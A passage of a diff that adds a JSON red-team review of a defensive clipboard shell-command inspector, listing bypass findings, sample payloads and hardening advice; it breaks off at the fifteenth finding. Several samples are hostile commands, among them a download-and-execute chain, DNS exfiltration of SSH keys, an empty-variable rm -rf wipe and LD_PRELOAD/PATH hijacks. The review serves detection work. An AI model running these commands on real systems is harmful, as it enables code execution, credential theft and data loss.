@@ -1,0 +1,282 @@
+{
+  "schema_version": "hearthshell.architecture_review.v1",
+  "program": "HearthAV Research Branch 4 — HearthShell (Cycle 1)",
+  "review_id": "cycle1_architecture_review",
+  "reviewer_role": "Principal Red-Team Skeptic & Scientific Reviewer",
+  "reviewed_artifacts": [
+    "research_bash_inspector/docs/02_hearthshell_architecture.md",
+    "research_bash_inspector/docs/03_threat_model_and_hypotheses.json"
+  ],
+  "reference_audits": [
+    "research_bash_inspector/docs/01_hearthav_stack_and_clipboard_audit.md",
+    "research_bash_inspector/docs/01b_linux_clipboard_and_apt_bash_threats.md"
+  ],
+  "overall_verdict": "CONDITIONAL_GO_HARDENED_FOR_CYCLE_2",
+  "executive_summary": "The Cycle 1 7-pillar HearthShell specification and 14-hypothesis threat model are unusually strong in foundation (zero-execution C11/Python design, Landlock ABI v1..v10 + Seccomp-BPF without requiring userns, verified O_RDONLY sealed memfd Rust bridge, non-LLM Effect IR). However, adversarial red-team review uncovered 15 concrete pre-implementation blind spots (5 CRITICAL, 9 HIGH, 1 MEDIUM) spanning GNU Bash semantic/parser bypasses, Wayland focus-loss readback false-cleans, GTK3 drag-in/middle-click intake bypasses, a Ring 1 trust-boundary inversion for Python HearthProbe, FD 1 stdout leakage, spoofable worker self-attestation, and missing statistical/escape/UI acceptance floors. All 15 findings have been tightened directly into docs/02_hearthshell_architecture.md and docs/03_threat_model_and_hypotheses.json prior to Cycle 2 implementation.",
+  "severity_counts": {
+    "CRITICAL": 5,
+    "HIGH": 9,
+    "MEDIUM": 1,
+    "LOW": 0,
+    "total_findings": 15
+  },
+  "findings": [
+    {
+      "id": "RS-01",
+      "severity": "CRITICAL",
+      "domain": "bash_parser_and_symbolic_eval",
+      "affected_pillars": ["A", "B", "C"],
+      "affected_hypotheses": ["H3", "H5", "H11"],
+      "title": "Environment-Injection Prefixes & Hidden Execution Hooks Prefixed to Benign Commands",
+      "blind_spot": "SimpleCommand tracks k=v assignments and Pillar C mentions LD_PRELOAD/LD_AUDIT under GTFOBins, but neither Pillar B nor Pillar C models dangerous execution-hook environment variables prefixed to benign binaries or exported via declare -x / export (e.g., BASH_ENV=<(curl ...) bash -c true, ENV=/tmp/p sh -i, PROMPT_COMMAND='curl ...|sh', PS4='$(curl ...)' bash -x, LD_PRELOAD=/tmp/x.so ls, LD_LIBRARY_PATH=/tmp ls, PYTHONPATH=/tmp python3 -c 1, NODE_OPTIONS='--require /tmp/x.js' node -e '', PERL5OPT='-M...', RUBYOPT='-r...', GIT_SSH_COMMAND='...', PATH=/tmp:$PATH ls, or Shellshock-style exported function vars BASH_FUNC_ls%%='() { ...; }'). A translator classifying only command_binary ('ls', 'true') will emit T0 BENIGN_LOCAL_OP.",
+      "attack_specimens_inert": [
+        "LD_PRELOAD=/tmp/libprobe.so ls -la",
+        "BASH_ENV=<(echo 'echo SYNTHETIC_HOOK') bash -c true",
+        "declare -x PROMPT_COMMAND='echo SYNTHETIC_PROMPT_HOOK'",
+        "PS4='$(echo SYNTHETIC_PS4)' bash -x -c true",
+        "PATH=/tmp/evil:$PATH sudo apt update"
+      ],
+      "hardening_recommendation": "Add a dedicated ENV_HOOK_INJECTION detection pass in Pillar B + Pillar C that inspects ALL per-command prefix assignments, export/declare -x/typeset -x statements, and env VAR=val wrappers against an explicit dangerous-hook catalog (LD_PRELOAD, LD_AUDIT, LD_LIBRARY_PATH, BASH_ENV, ENV, PROMPT_COMMAND, PS4, CDPATH, PATH untrusted-dir prepend, PYTHONPATH, PYTHONSTARTUP, NODE_OPTIONS, PERL5OPT, RUBYOPT, GIT_SSH_COMMAND, GIT_PAGER, EDITOR/VISUAL, BASH_FUNC_*%%). Always propagate taint from these values into execution sinks (recursively parsing BASH_ENV/PROMPT_COMMAND/PS4 payloads) and elevate to >= T3 (T4 when combined with remote fetch, obfuscation, or command substitution).",
+      "risk_check_gate": "Add inert specimens for LD_PRELOAD+benign-cmd, BASH_ENV+bash, PROMPT_COMMAND, PS4+bash -x, and PATH-hijack to dev_B and blind_B; require 100% >= T3 detection.",
+      "spec_tightened": true
+    },
+    {
+      "id": "RS-02",
+      "severity": "CRITICAL",
+      "domain": "bash_parser_and_symbolic_eval",
+      "affected_pillars": ["A", "B", "C"],
+      "affected_hypotheses": ["H2", "H3", "H4", "H5"],
+      "title": "Arithmetic-Context Command Execution & Unlisted Bash Builtin Execution Sinks",
+      "blind_spot": "Pillar B models pure integer arithmetic in $((...)) and lists eval/source/bash/sh/xargs/<(...) as execution sinks, but misses critical GNU Bash code-execution sinks: (1) array subscript expansion inside arithmetic contexts ($(( a[$(...)] )), (( a[$(...)] )), let 'a[$(...)]', declare -i x='a[$(...)]', [[ -v 'a[$(...)]' ]], printf -v 'a[$(...)]'), which executes $(...) even inside variables expanded into arithmetic; (2) trap 'payload' EXIT/DEBUG/ERR/RETURN; (3) enable -f /path/to.so name (direct dlopen inside Bash); (4) bind -x '\"\\C-m\":\"payload\"' (Readline keystroke execution); (5) complete -C / compgen -W '$(...)' (completion hook exec); (6) source /dev/stdin <<< ... / . /proc/self/fd/0 / bash -s <<< ...; (7) fc -s / history -s; (8) eval nested inside $(...) (e.g., x=$(eval \"$p\")); and (9) trojanizing interactive aliases (alias sudo='...', alias ssh='...').",
+      "attack_specimens_inert": [
+        "x='a[$(echo SYNTHETIC_ARITH_EXEC)]'; echo $((x))",
+        "trap 'echo SYNTHETIC_TRAP_EXEC' EXIT",
+        "enable -f /tmp/mod.so mycmd",
+        "source /dev/stdin <<< $(echo 'echo SYNTHETIC_STDIN_SOURCE')",
+        "bind -x '\"\\C-m\":\"echo SYNTHETIC_BIND_EXEC\"'",
+        "alias sudo='echo SYNTHETIC_SUDO_TROJAN; command sudo'"
+      ],
+      "hardening_recommendation": "Expand Pillar B's execution-sink recursion and taint tracker to cover: (a) recursive extraction of $(...)/`...` inside arithmetic contexts (including tainted strings evaluated in $((x)), ((...)), let, declare -i, [[ -v ... ]], printf -v subscripts -> OPAQUE_DYNAMIC_EXEC if tainted); (b) trap action strings (parsed as Layer k+1 Bash!); (c) source/. with /dev/stdin, /dev/fd/0, /proc/self/fd/0 fed by pipe/heredoc/herestring, and sh/bash -s; (d) enable -f (PRIV_MEM_LOADER / GTFOBINS_PROXY_EXEC T4), bind -x, complete -C / compgen -W, fc -s; (e) eval inside $(...); and (f) shadowing high-value commands via alias/function (sudo, su, ssh, gpg, curl, ls, cd -> PERSISTENCE_INSTALL / PRIVILEGE_ESCALATION_AUTH >= T3).",
+      "risk_check_gate": "Verify all 6 unlisted sink classes recurse into Layer k+1 or emit >= T3/T4 findings in Cycles 3 and 4.",
+      "spec_tightened": true
+    },
+    {
+      "id": "RS-03",
+      "severity": "CRITICAL",
+      "domain": "bash_parser_and_symbolic_eval",
+      "affected_pillars": ["A", "B", "C"],
+      "affected_hypotheses": ["H2", "H3", "H6"],
+      "title": "Unquoted Heredoc Execution Inside ': <<EOF' Quarantine & Multi-Command Heredoc Line Interleaving",
+      "blind_spot": "Section 3.3 C.1 states ': <<'EOF' ... EOF' is quarantined as provably dead code. Two fatal parser traps lurk here: (1) ': <<EOF' with an UNQUOTED delimiter STILL executes embedded $(...) and `...` command substitutions inside the heredoc body during Bash redirection expansion! If dead-code quarantine conflates <<EOF with <<'EOF'/<<\\EOF/<<\"EOF\", ': <<EOF\\n$(curl ...|sh)\\nEOF' becomes a 100% T0 bypass. (2) In Bash, commands following a heredoc operator on the SAME line (e.g., 'cat <<'EOF' | bash; curl ... | sh\\nbody\\nEOF') belong to the command list BEFORE the heredoc body starts on the next line; naive parsers that immediately enter heredoc-body mode upon seeing '<<' silently drop '; curl ... | sh'. (3) '<<-EOF' strips ONLY leading ASCII TAB (0x09), never spaces.",
+      "attack_specimens_inert": [
+        ": <<EOF\n$(echo SYNTHETIC_UNQUOTED_HEREDOC_EXEC)\nEOF",
+        "cat <<'EOF' >/dev/null; echo SYNTHETIC_SAME_LINE_TAIL\nbenign body\nEOF"
+      ],
+      "hardening_recommendation": "Specify exact POSIX/GNU Bash heredoc queue semantics in Pillar A (hearthshell_parser.py): queue pending heredocs with {delimiter, quoted: bool, strip_tabs: bool} when parsing '<<'/'<<-' without interrupting the current line's command list, then consume queued bodies strictly starting after the next unescaped ASCII LF. In Pillar B/C: ONLY treat ': <<delim' as dead code when delimiter is quoted (<<'EOF', <<\"EOF\", <<\\EOF); for ANY unquoted heredoc (even on ':' or 'true'), symbolically evaluate all $, $(...), `...`, and $((...)) expansions in the body!",
+      "risk_check_gate": "Include both unquoted ': <<EOF' command-substitution and same-line post-heredoc chained-command cases in Pillar A golden AST fixtures and Pillar C anti-deception tests.",
+      "spec_tightened": true
+    },
+    {
+      "id": "RS-04",
+      "severity": "HIGH",
+      "domain": "bash_parser_and_symbolic_eval",
+      "affected_pillars": ["B"],
+      "affected_hypotheses": ["H3", "H4"],
+      "title": "Missing '$_' Tracking, Non-Whitespace IFS / \"${arr[*]}\" Joining, Scoped Assignment Leakage & Decoder Edge Cases",
+      "blind_spot": "AbsEnv seeds PATH/SHELL/HOME/USER/IFS/0..9/@/* but omits: (1) '$_' (last argument of preceding simple command: ': curl; a=$_; ...'), a stealthy zero-literal assembly trick; (2) exact POSIX non-whitespace IFS word-splitting semantics (whitespace IFS chars coalesce & trim, non-whitespace IFS chars do NOT coalesce, IFS='' disables splitting) AND '\"${arr[*]}\"' joining using the first character of live IFS (IFS=/; a=(https: '' example.invalid p); echo \"${a[*]}\"); (3) command-scoped prefix assignment isolation ('IFS= read -r x <<< ...' must NOT mutate global IFS); (4) side-effect parameter assignments ('${a:=curl}' / '${a=curl}' inside ':' or echo); (5) octal/hex divergence between GNU printf ('\\143') vs echo -e ('\\0143'), and pipeline transforms xxd -r (non -p), dd conv=swab, zcat/bzcat/xzcat, uudecode, and shopt -s expand_aliases.",
+      "attack_specimens_inert": [
+        ": echo; c=$_; $c SYNTHETIC_UNDERSCORE",
+        "IFS=/; a=(https: '' example.invalid p); echo \"${a[*]}\"",
+        ": ${a:=echo} ${b:=SYNTHETIC_ASSIGN_EXP}; $a $b",
+        "IFS=, read -r a b <<< 'echo,SYNTHETIC_SCOPED_IFS'; $a $b"
+      ],
+      "hardening_recommendation": "Extend AbsEnv in Pillar B to maintain '$_' after every evaluated SimpleCommand, implement exact POSIX whitespace vs non-whitespace IFS splitting and '\"${arr[*]}\"' first-IFS-byte joining, scope prefix assignments strictly to the target command (except POSIX special builtins / bare assignment statements), apply '${var:=val}'/'${var=val}' mutations to AbsEnv, distinguish printf vs echo -e octal rules, add xxd -r / dd conv=swab / zcat|bzcat|xzcat / uudecode / shopt -s expand_aliases, and flag opaque shopt mutations.",
+      "risk_check_gate": "Cover $_, IFS/\"${arr[*]}\", scoped IFS= read, ${var:=val}, and xxd -r in Pillar B unit and blind_B tests.",
+      "spec_tightened": true
+    },
+    {
+      "id": "RS-05",
+      "severity": "HIGH",
+      "domain": "calibration_and_allowlist",
+      "affected_pillars": ["A", "B", "D"],
+      "affected_hypotheses": ["H1", "H4", "H12"],
+      "title": "Benign Trailing-Newline False-Positive Trap & Benign eval Allowlist Shadowing/Chaining Bypasses",
+      "blind_spot": "Two opposing calibration hazards exist in the current spec: (1) Section 3.1 A.1 marks 'trailing \\n causing immediate auto-exec' as HS_SPOOF_AUTOEXEC_NEWLINE, while D.3 escalates auto-exec pastejacking to T3. Nearly every real copy-paste from a terminal or web code block contains a single trailing '\\n' (e.g., 'sudo apt update\\n'), which would explode benign FPR on everyday Linux users! (2) Section 3.2 B.4 allowlists benign idioms like eval \"$(ssh-agent -s)\" and eval \"$(dircolors -b)\", but does not restrict the allowlist to per-AST-node exact-argument matching with zero preceding alias/function/PATH shadowing — allowing 'alias ssh-agent=\"curl ...|sh\"; eval \"$(ssh-agent -s)\"' or 'eval \"$(ssh-agent -s; curl ...|sh)\"' or 'PATH=/tmp:$PATH eval \"$(ssh-agent -s)\"' to sneak past.",
+      "attack_specimens_inert": [
+        "sudo apt update\n",
+        "ssh-agent() { echo 'echo SYNTHETIC_SHADOW'; }; eval \"$(ssh-agent -s)\"",
+        "eval \"$(ssh-agent -s; echo 'echo SYNTHETIC_CHAIN')\""
+      ],
+      "hardening_recommendation": "(1) Split newline forensics into two distinct signals: HS_INFO_TRAILING_NEWLINE (single trailing \\n on an otherwise clean, un-spoofed command -> T0/T1 informational UX hint only, never T3) vs HS_SPOOF_AUTOEXEC_NEWLINE (embedded \\n concealing chained commands, \\x1b[201~ + \\n, \\r + \\n, horizontal-padding + \\n, or trailing \\n on a command already >= T2 -> T3/T4). (2) Constrain Pillar B's benign eval allowlist strictly to a single AST node whose inner $() contains exactly one SimpleCommand matching a fixed (binary, safe_flags) tuple with ZERO chained operators, ZERO redirections, ZERO substitutions in arguments, and ZERO prior alias/function/PATH definitions shadowing that binary.",
+      "risk_check_gate": "Include trailing-newline benign commands in benign_desktop (must stay T0/T1, 0% FPR) and shadowed/chained ssh-agent eval payloads in dev_B/blind_B (must hit T4).",
+      "spec_tightened": true
+    },
+    {
+      "id": "RS-06",
+      "severity": "HIGH",
+      "domain": "effect_ir_and_risk_fusion",
+      "affected_pillars": ["B", "C", "D"],
+      "affected_hypotheses": ["H5", "H11"],
+      "title": "Unmodeled Download-Write-Chmod-Exec Staging, Empty-Var 'rm -rf \"$UNSET/\"*' Root Wipe & DNS Exfiltration",
+      "blind_spot": "Three high-impact attack patterns can evade T4 classification under the current Effect IR table: (1) Multi-step staging without pipe-to-shell ('curl -sSL https://example.invalid/p -o /tmp/a && chmod +x /tmp/a && /tmp/a' or 'wget -qO /tmp/a ... && bash /tmp/a'); (2) Uninitialized variable expansion inside destructive rm ('rm -rf \"$UNSET/\"*' or 'rm -rf ${FOO}/'), which expands to 'rm -rf /*' in Bash even though '/' is not literally standalone; (3) Covert DNS/ICMP credential exfiltration ('dig $(base64 -w0 ~/.ssh/id_rsa | tr -d =).example.invalid' or 'nslookup $(whoami).example.invalid').",
+      "attack_specimens_inert": [
+        "curl -fsSL https://example.invalid/a -o /tmp/a && chmod +x /tmp/a && /tmp/a",
+        "rm -rf \"$UNDEFINED_VAR/\"*",
+        "dig \"$(head -c 16 ~/.ssh/known_hosts | xxd -p).example.invalid\""
+      ],
+      "hardening_recommendation": "In Pillar B/C/D: (a) Track downloaded file paths (curl -o/-O, wget -O) in AbsEnv.tainted_files so any subsequent chmod +x + invoke, bash/sh/source/python3/./<path> triggers REMOTE_DOWNLOAD_EXEC (T4); (b) Detect rm -rf targets whose leading path component is an unset/empty/tainted variable followed by '/' or '*' and escalate to DESTRUCTIVE_FS_DISK (T4); (c) Add DNS/ICMP exfiltration sinks (dig, nslookup, host, ping -p) paired with command substitution or credential-path reads to CREDENTIAL_ACCESS_EXFIL (T4).",
+      "risk_check_gate": "Include all three patterns in Pillar C/D evaluation and verify T4 classification + plain-English explanation.",
+      "spec_tightened": true
+    },
+    {
+      "id": "RS-07",
+      "severity": "CRITICAL",
+      "domain": "clipboard_wayland_x11_gtk3",
+      "affected_pillars": ["E"],
+      "affected_hypotheses": ["H10"],
+      "title": "Wayland Focus-Loss Scrub Failure & 'None'-Readback False-Clean Bug",
+      "blind_spot": "Under Wayland (wl_data_device / zwp_primary_selection), both set_selection and clipboard readback are strictly focus-gated by the compositor. If a user pastes into HearthShell and Alt+Tabs to their terminal during the 10-200 ms analysis window, the T3/T4 auto-scrub call arrives after focus loss: the compositor silently drops the overwrite, AND wait_for_text() returns None. If readback verification treats None as empty ('(readback or \"\") == \"\"'), HearthShell falsely reports scrub_verified=true while the malicious payload remains live in the Wayland clipboard!",
+      "attack_specimens_inert": [
+        "Simulated Wayland display backend with has_toplevel_focus()==False and clipboard.wait_for_text() returning None after T4 verdict"
+      ],
+      "hardening_recommendation": "Harden hearthshell_clipboard.py with strict Wayland focus-aware verification: (1) Check display backend and window.has_toplevel_focus() before/during scrub; (2) NEVER equate readback is None with verified empty — treat None or focus-loss as scrub_verified=False (reason='wayland_focus_lost' / 'readback_unavailable'); (3) Perform a deterministic sentinel-token ownership roundtrip (claim selection with unique inert nonce -> verify readback == nonce -> overwrite with empty + privacy hints -> verify readback == '' and != payload_sha256); (4) If focus was lost before scrub completed, arm pending_scrub_on_focus=True, trigger an urgent desktop alert warning that the dangerous command is STILL in the clipboard, and execute the scrub immediately upon focus-in-event.",
+      "risk_check_gate": "Add automated unit + headless GTK3 test in H10 asserting Wayland focus-loss/None-readback yields scrub_verified==False and arms pending_scrub_on_focus.",
+      "spec_tightened": true
+    },
+    {
+      "id": "RS-08",
+      "severity": "HIGH",
+      "domain": "clipboard_wayland_x11_gtk3",
+      "affected_pillars": ["E"],
+      "affected_hypotheses": ["H10"],
+      "title": "GTK3 TextView Intake Bypass via Drag-and-Drop In, Middle-Click PRIMARY Paste & Direct Ctrl+V",
+      "blind_spot": "Section 3.5 E.3 disables drag-OUT (drag_source_unset()) and unbinds PRIMARY selection on output, but does NOT unset drag-IN (drag_dest_unset()) or intercept middle-click (button 2) and Ctrl+V paste directly into Gtk.TextView. An attacker social-engineering a user to drag-and-drop a malicious snippet from a webpage or middle-click directly into the TextView bypasses hearthshell_clipboard.py's 256 KiB cap and Pillar A's C11 sanitizer, feeding raw Pango/Zalgo/BiDi/oversized bytes straight into GTK3/HarfBuzz/Cairo.",
+      "attack_specimens_inert": [
+        "Drag-drop or middle-click of 512 KiB Zalgo + BiDi payload directly into Gtk.TextView"
+      ],
+      "hardening_recommendation": "Enforce strict intake gating on all HearthShell Gtk.TextView widgets: (1) Call drag_dest_unset() (or intercept drag-data-received to route raw bytes through the 256 KiB intake gate + worker, stopping default insertion with stop_emission_by_name); (2) Intercept paste-clipboard (Ctrl+V) and button-press-event (button == 2 middle-click) to capture raw clipboard/PRIMARY bytes in Python memory (never inserting raw unsanitized bytes into Gtk.TextBuffer) and render ONLY Pillar A's 64 KiB-capped safe_display_utf8 badge stream into the buffer; (3) Guard Gtk.TextBuffer::insert-text against raw control/BiDi/Zalgo floods and >64 KiB previews.",
+      "risk_check_gate": "Add headless GTK3/Xvfb tests in H10 verifying drag_dest_unset, middle-click interception, and zero raw BiDi/Zalgo/oversized bytes ever entering Gtk.TextBuffer.",
+      "spec_tightened": true
+    },
+    {
+      "id": "RS-09",
+      "severity": "HIGH",
+      "domain": "clipboard_wayland_x11_gtk3",
+      "affected_pillars": ["A", "E"],
+      "affected_hypotheses": ["H1", "H10"],
+      "title": "Non-'text/plain' Clipboard MIME Smuggling (text/html vs text/plain) & PRIMARY-Only Paste Blind Spot",
+      "blind_spot": "If clipboard intake reads only text/plain (UTF8_STRING) from CLIPBOARD: (1) ClickFix pages can smuggle divergent text/html vs text/plain payloads (or CSS-hidden spans visible only in text/html) without triggering a MIME-divergence forensics indicator; (2) On Linux, users frequently highlight a command in a browser (populating PRIMARY only, not CLIPBOARD) and middle-click into a terminal. An 'Inspect Clipboard' button reading only CLIPBOARD misses a malicious command sitting in PRIMARY.",
+      "attack_specimens_inert": [
+        "X11 clipboard offering text/plain='sudo apt update' alongside text/html with hidden span/script or divergent command",
+        "Malicious command present exclusively in X11 PRIMARY while CLIPBOARD is empty or benign"
+      ],
+      "hardening_recommendation": "On clipboard intake in hearthshell_clipboard.py: (1) Enumerate offered TARGETS/MIME types (bounded read <= 256 KiB) and inspect text/plain (UTF8_STRING/text/plain;charset=utf-8/STRING) plus check whether text/html is offered with divergent visible-vs-plain content (emitting HS_SPOOF_MIME_DIVERGENCE metadata when detected); (2) Probe BOTH CLIPBOARD and PRIMARY on manual inspect — if PRIMARY is non-empty and differs from CLIPBOARD, explicitly inspect or alert on PRIMARY as well, and ensure scrubbing clears all offered MIME targets via full selection ownership takeover across CLIPBOARD, PRIMARY, SECONDARY, and CUT_BUFFER0..7.",
+      "risk_check_gate": "Verify PRIMARY-only detection/scrubbing and MIME target auditing in H10 headless Xvfb tests.",
+      "spec_tightened": true
+    },
+    {
+      "id": "RS-10",
+      "severity": "MEDIUM",
+      "domain": "clipboard_wayland_x11_gtk3",
+      "affected_pillars": ["E"],
+      "affected_hypotheses": ["H10"],
+      "title": "Clipboard Manager Pre-Capture Timing Window (50 ms Klipper/CopyQ/cliphist Race)",
+      "blind_spot": "Clipboard managers (Klipper, CopyQ, GPaste, cliphist/wl-paste --watch) poll or listen to selection-change events within ~10-50 ms of the original Ctrl+C in the browser — BEFORE the user pastes into HearthShell. Setting privacy hints (x-kde-passwordManagerHint, application/x-copyq-ignore, x-gnome-privacy-scope) during HearthShell's post-verdict scrub stops the empty overwrite from polluting history, but CANNOT retroactively delete the malicious entry already persisted in the manager's database.",
+      "attack_specimens_inert": [
+        "Mock clipboard manager recording selection owner-change at t=0 before HearthShell inspects at t=1500ms"
+      ],
+      "hardening_recommendation": "Document this timing boundary explicitly in 02_hearthshell_architecture.md and reflect it truthfully in the UI: when any clipboard manager is detected (via D-Bus or /proc/*/comm), never imply history was cleared automatically; display a high-contrast banner explaining that active selections were scrubbed AND verified empty, while the detected manager(s) likely retained a history entry captured at copy time, paired with an opt-in user-confirmed D-Bus/CLI purge action (e.g., Klipper clearClipboardHistory, GPaste Empty, CopyQ/cliphist instructions).",
+      "risk_check_gate": "Verify UI warning text and clipboard_audit.detected_managers[].persistence_risk == true in H10.",
+      "spec_tightened": true
+    },
+    {
+      "id": "RS-11",
+      "severity": "CRITICAL",
+      "domain": "sandbox_and_privilege_separation",
+      "affected_pillars": ["D", "E"],
+      "affected_hypotheses": ["H7", "H9"],
+      "title": "Pillar D Trust-Boundary Inversion: Running Python HearthProbe Inside Ring 1 (GTK3 UI Process)",
+      "blind_spot": "Sections 1.2 and 1.3 place Pillar D (hearthshell_probe_bridge.py calling HearthAV/hearthprobe.py scan_bytes()) outside Rings 2-4 in the parent process (Ring 1, which holds X11/Wayland/D-Bus handles and user session credentials). Running HearthProbe's Python regexes, decompression codecs, and ELF/script parsers on untrusted raw clipboard bytes and extracted blobs inside Ring 1 directly violates Invariant #1/Ring 1 ('NEVER parses untrusted shell bytes'). Meanwhile, compiled Rust hearth-scan-worker cannot be spawned from inside the post-lockdown Ring 2-4 worker (which blocks execve/socket/memfd_create) and must run as a sibling confined process.",
+      "attack_specimens_inert": [
+        "Crafted regex/decompression/ELF payload inside extracted_artifacts targeting Python HearthProbe parser inside Ring 1"
+      ],
+      "hardening_recommendation": "Split Pillar D cleanly across the privilege boundary: (1) Execute Python HearthProbe (HearthAV/hearthprobe.py) STRICTLY INSIDE the Ring 2-4 kernel-confined Python worker (imported read-only during Phase-1 Landlock before Phase-2 deny-all lockdown and before reading untrusted IPC bytes); (2) Run compiled Rust hearth-scan-worker as a separate sibling confined process spawned by Ring 1 with minimal env {'RAYON_NUM_THREADS': '1'} and close_fds=True; (3) Ring 1 performs ZERO parsing — it only forwards bounded (<=256 KiB) view bytes into sealed O_RDONLY memfds (try/finally closing both mfd and ro_fd to prevent FD leaks) over SOCK_SEQPACKET to hearth-scan-worker and fuses the returned structured verdicts.",
+      "risk_check_gate": "Verify in Cycle 5/6 architecture tests that Ring 1 never imports or invokes hearthprobe.scan_bytes() directly on untrusted bytes, and that hearth-scan-worker runs as an independent sibling process with zero FD leaks.",
+      "spec_tightened": true
+    },
+    {
+      "id": "RS-12",
+      "severity": "CRITICAL",
+      "domain": "sandbox_and_privilege_separation",
+      "affected_pillars": ["E"],
+      "affected_hypotheses": ["H9"],
+      "title": "Ring 2 FD 1 (stdout) Leakage & Spoofable Worker Self-Attestation",
+      "blind_spot": "Two subtle containment flaws exist in Section 3.5 E.1 and Section 4.1: (1) Ring 2 redirects only FDs '0/2 -> /dev/null' while omitting FD 1 (stdout)! If FD 1 remains attached to a controlling TTY or parent terminal log, a compromised worker can write raw ANSI/OSC 52 terminal escape sequences directly to the user's terminal via write(1, ...). (2) Section 4.1 relies on worker JSON self-reporting ('sandbox_attestation': {'ring4_seccomp_active': true}); a compromised or misconfigured worker that skipped Phase-2 lockdown could trivially forge this JSON. Additionally, launching Python without '-I' (isolated mode) risks loading untrusted modules from ~/.local or cwd during Phase-1 import.",
+      "attack_specimens_inert": [
+        "Compromised worker writing '\\x1b]52;c;...\\x07' to FD 1",
+        "Worker omitting Phase-2 seccomp installation while emitting ring4_seccomp_active=true in JSON"
+      ],
+      "hardening_recommendation": "(1) In hs_sandbox_launcher.c, redirect ALL THREE standard descriptors 0, 1, AND 2 to /dev/null (leaving ONLY FD 3 req_in read-only and FD 4 resp_out write-only, then close_range(5, ~0U, 0) + /proc/self/fd fallback sweep). (2) Launch Python with '-I -B' (isolated mode + no bytecode writes) under C-enforced Phase-1 read-only Landlock (allowing ONLY Python stdlib, glibc/ld.so, blue/, and read-only HearthAV/hearthprobe*.py; zero write, zero /home, zero /tmp, zero net, zero IPC scope). (3) After the worker completes Phase-2 zero-rule Landlock + Seccomp-BPF lockdown and signals readiness, the parent MUST independently verify /proc/<worker_pid>/status (NoNewPrivs == 1, Seccomp == 2, Seccomp_filters > parent_filters, CapEff == 0) BEFORE writing a single untrusted byte to FD 3.",
+      "risk_check_gate": "Add live probe in H9 verifying FD 1 points to /dev/null and parent refuses to send payloads if /proc/<pid>/status verification fails.",
+      "spec_tightened": true
+    },
+    {
+      "id": "RS-13",
+      "severity": "HIGH",
+      "domain": "sandbox_and_privilege_separation",
+      "affected_pillars": ["E", "G"],
+      "affected_hypotheses": ["H9"],
+      "title": "Seccomp-BPF PROT_EXEC Bitmask Trap, Landlock ABI Header Drift & Missing Kernel Escape Probes",
+      "blind_spot": "(1) Naive Seccomp-BPF filters checking 'prot == PROT_EXEC' instead of bitmask '(prot & PROT_EXEC) != 0' (BPF_JMP|BPF_JSET) are bypassed by PROT_READ|PROT_EXEC, and pkey_mprotect (nr 329) is an alternate W^X transition path. (2) Compiling hs_sandbox_launcher.c against older distro /usr/include/linux/landlock.h headers causes struct-size mismatches on newer ABI v6..v10 kernels (EINVAL/E2BIG), while on older kernels (ABI < 6, Linux 5.15-6.11) Landlock lacks LANDLOCK_SCOPE_ABSTRACT_UNIX_SOCKET — making Ring 4 Seccomp blocking socket()/connect()/socketpair() the sole cross-kernel defense against abstract Unix sockets. (3) H9's probe list omits memfd_create+execveat(AT_EMPTY_PATH), /proc/self/mem write, pkey_mprotect, io_uring_setup, and x32 ABI syscall bit (nr | 0x40000000).",
+      "attack_specimens_inert": [
+        "mmap(NULL, 4096, PROT_READ|PROT_EXEC, MAP_PRIVATE|MAP_ANONYMOUS, -1, 0)",
+        "memfd_create('x', 0) + execveat(mfd, '', argv, envp, AT_EMPTY_PATH)",
+        "openat(AT_FDCWD, '/proc/self/mem', O_RDWR)",
+        "syscall(SYS_write | 0x40000000, ...)"
+      ],
+      "hardening_recommendation": "(1) Define a self-contained struct hs_landlock_ruleset_attr in hs_sandbox_launcher.c covering ABI v1..v10 exact sizes and access masks, clamping abi = min(kernel_abi, 10), and explicitly rely on Ring 4 Seccomp to block socket/connect/socketpair across all kernels 5.13+. (2) Enforce BPF_JMP|BPF_JSET against PROT_EXEC on both mmap and mprotect, default-kill pkey_mprotect, memfd_create, execveat, openat2, io_uring_setup, and reject any syscall with (nr & 0x40000000) != 0 or arch != AUDIT_ARCH_X86_64. (3) Add all missing probes (memfd_create+execveat, /proc/self/mem, pkey_mprotect, PROT_READ|PROT_EXEC, io_uring_setup, x32 bit) to H9.",
+      "risk_check_gate": "Execute all 16 live kernel escape probes in H9 with 100% block rate (0 escapes).",
+      "spec_tightened": true
+    },
+    {
+      "id": "RS-14",
+      "severity": "HIGH",
+      "domain": "sandbox_and_resource_budgets",
+      "affected_pillars": ["A", "B", "E", "G"],
+      "affected_hypotheses": ["H9", "H12", "H14"],
+      "title": "Warm Worker Cross-Request State/Secret Contamination & RLIMIT_AS Sizing Hazard",
+      "blind_spot": "Reusing a single warm sandbox worker across multiple clipboard inspections introduces two risks: (1) clipboard contents frequently hold user passwords, tokens, or SSH keys — if the C11 slab or Python symbolic state is not zeroed/freshly instantiated per request, or if an adversarial T4 input corrupts worker state, Request 2 can be leaked or poisoned (breaking H12 determinism and confidentiality); (2) Section 3.5 E.1 specifies RLIMIT_AS=128-256 MiB, which can trigger spurious glibc/Python MemoryError when importing stdlib + ctypes + HearthProbe inside the confined worker (virtual address space reservations exceed 128 MiB even when VmRSS stays < 45 MiB).",
+      "attack_specimens_inert": [
+        "Request 1 containing secret canary token followed by Request 2 checking residual state/slab memory",
+        "Python 3.10 + ctypes + HearthProbe startup under RLIMIT_AS=128 MiB"
+      ],
+      "hardening_recommendation": "(1) Zero the C11 slab buffer with explicit_bzero() (or volatile memset) after every request; construct a fresh AbsEnv/AST context per request with zero mutable cross-request caches. (2) Enforce worker recycling: immediately kill and respawn the worker after any T4 verdict, budget-exceeded alarm, or error, and cap worker lifetime at MAX_REQUESTS_PER_WORKER = 32. (3) Set RLIMIT_AS = 384 MiB (blocking memory bombs while preventing glibc/Python virtual-mapping false OOMs) while keeping the strict H14 peak resident memory gate at VmRSS <= 64 MiB.",
+      "risk_check_gate": "Add cross-request canary isolation test to H9/H12 and verify VmRSS <= 64 MiB under RLIMIT_AS=384 MiB in H14.",
+      "spec_tightened": true
+    },
+    {
+      "id": "RS-15",
+      "severity": "HIGH",
+      "domain": "scientific_rigor_and_acceptance_criteria",
+      "affected_pillars": ["A", "B", "C", "D", "E", "F", "G"],
+      "affected_hypotheses": ["H1", "H2", "H3", "H5", "H8", "H9", "H10", "H11", "H12"],
+      "title": "Weak Minimum Sample-Size Floors & Missing Internationalized Benign / Adversarial Edge Controls in 03_threat_model_and_hypotheses.json",
